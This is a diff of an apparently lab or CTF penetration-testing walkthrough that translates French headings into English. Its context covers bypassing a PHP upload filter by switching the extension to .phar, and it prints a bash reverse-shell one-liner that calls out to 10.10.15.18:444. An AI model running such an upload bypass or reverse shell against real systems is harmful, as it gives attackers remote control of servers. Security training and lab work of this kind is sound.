@@ -129,7 +129,7 @@ Using Burp Suite to intercept and analyze traffic to understand operating errors
 
 <figure><img src="../../../.gitbook/assets/image (1730).png" alt=""><figcaption></figcaption></figure>
 
-#### Modification de l'extension PHP :
+#### PHP Extension Modification:
 
 Change the file extension from `.php` to `.phar` in the `filename` variable, and make sure the location is successfully accepted
 
@@ -159,7 +159,7 @@ Using a GitHub project tool to bypass PHP file download restrictions and get she
 
 <figure><img src="../../../.gitbook/assets/image (2054).png" alt=""><figcaption></figcaption></figure>
 
-**Lancement d'une Reverse Shell:**
+**Launching a Reverse Shell:**
 
 ```bash
 /usr/bin/bash -c 'bash -i >& /dev/tcp/10.10.15.18/444 0>&1'
